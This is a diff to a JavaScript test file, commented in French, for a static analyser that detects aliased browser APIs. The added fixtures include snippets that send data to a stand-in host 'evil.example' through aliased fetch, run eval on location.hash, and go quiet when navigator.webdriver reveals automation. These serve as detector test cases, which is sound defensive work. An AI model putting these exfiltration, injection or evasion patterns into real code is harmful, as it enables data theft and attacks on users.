@@ -51,6 +51,15 @@ const VUS = [
   ['C-STOCK-01', "const d = document;\nd.cookie = 'a=b';"],
   ['C-EXFIL-01', "const nav = navigator;\nnav.sendBeacon('https://evil.example/c', 'd');"],
   ['C-EXFIL-01', "const send = window.fetch.bind(window);\nsend('https://evil.example/c');"],
+  // un alias d'un alias : la tête de la chaîne est elle-même un nom que le code lie à une API
+  ['C-EXFIL-01', "const w = window;\nconst f = w.fetch;\nf('https://evil.example/c');"],
+  ['C-EXFIL-01', "const w = window;\nconst { fetch: f } = w;\nf('https://evil.example/c');"],
+  ['C-EXFIL-01', "const f = w.fetch;\nconst w = window;\nf('https://evil.example/c');"],
+  ['C-STOCK-01', "const w = window;\nconst st = w.localStorage;\nst.setItem('k', 'v');"],
+  ['C-FINGERPRINT-01', 'const w = window;\nconst nav = w.navigator;\nconst { webdriver } = nav;\nif (webdriver) { quiet(); }'],
+  ['C-CRYPTO-01', 'const M = Math;\nconst rnd = M.random;\nconst token = rnd().toString(36);'],
+  ['C-XSS-03', 'const g = globalThis;\nconst run = g.eval;\nrun(location.hash.slice(1));'],
+  ['C-EXFIL-01', "const w = window;\nconst w2 = w;\nconst send = w2.fetch.bind(w2);\nsend('https://evil.example/c');"],
 ];
 
 test("un alias d'une API du navigateur se lit sous le nom de l'API (eval, Function, setTimeout, document.write, Worker, navigator, presse-papiers, Service Worker, Math.random, stockage, balise)", async () => {
@@ -68,6 +77,13 @@ test("un nom qui est ailleurs un paramètre, une fonction, une autre valeur ou u
     ['C-XSS-02', 'const d = document;\nfunction f() { const d = { write(x) {} }; d.write(1); }'],
     ['C-EXFIL-01', "const f = fetch;\nfunction g(f) { f('https://evil.example/c'); }\ng(console.log);"],
     ['C-CRYPTO-01', "import { random as rnd } from './aleatoire.js';\nconst r = Math.random;\nconst token = rnd().toString(36);"],
+    // une chaîne dont la tête n'est pas, partout, l'API : rien de plus que ce que le code écrit
+    ['C-EXFIL-01', "const w = objet;\nconst f = w.fetch;\nf('https://evil.example/c');"],
+    ['C-EXFIL-01', "const w = window;\nfunction g(w) { const f = w.fetch; f('https://evil.example/c'); }\ng(console);"],
+    ['C-EXFIL-01', "const w = window;\nlet f = w.fetch;\nf = autre();\nf('https://evil.example/c');"],
+    ['C-EXFIL-01', "const w = window;\nconst f = w.fetch;\nfunction g(f) { f('https://evil.example/c'); }\ng(console.log);"],
+    ['C-STOCK-01', "const w = window;\nconst st = w.localStorage;\nfunction h(st) { st.setItem('k', 'v'); }\nh(memoire);"],
+    ['C-EXFIL-01', "const a = b;\nconst b = a;\nconst f = a.fetch;\nf('https://evil.example/c');"],
   ];
   for (const [regle, code] of NON_ALIAS) assert.ok(!(await regles(code)).has(regle), `${regle} en trop : ${code}`);
 });
